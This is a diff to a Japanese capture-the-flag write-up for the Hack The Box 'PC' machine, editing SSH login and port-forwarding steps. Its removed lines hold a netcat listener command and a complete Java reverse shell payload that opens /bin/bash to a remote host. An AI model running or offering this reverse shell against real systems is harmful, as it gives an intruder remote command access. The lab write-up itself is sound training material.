@@ -185,24 +185,10 @@ sau/HereIsYourPassWord1431 でSSHログインできた。
 get user flag !
 
 ```
+$ ssh pc.htb -l sau
+
 sau@pc:~$ id
 uid=1001(sau) gid=1001(sau) groups=1001(sau)
-```
-
-### Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
 ```
 
 ## 管理者権限を取得
@@ -231,7 +217,7 @@ tcp6       0      0 :::50051                :::*                    LISTEN      
 ローカルポートフォワーディングを行ってブラウザでアクセスする。
 
 ```local
-$ ssh -L 8000:127.0.0.1:8000 sau@10.129.37.201
+$ ssh -L 8000:127.0.0.1:8000 sau@pc.htb
 ```
 
 上記コマンドはSSHによるポートフォワーディングを行うもので、
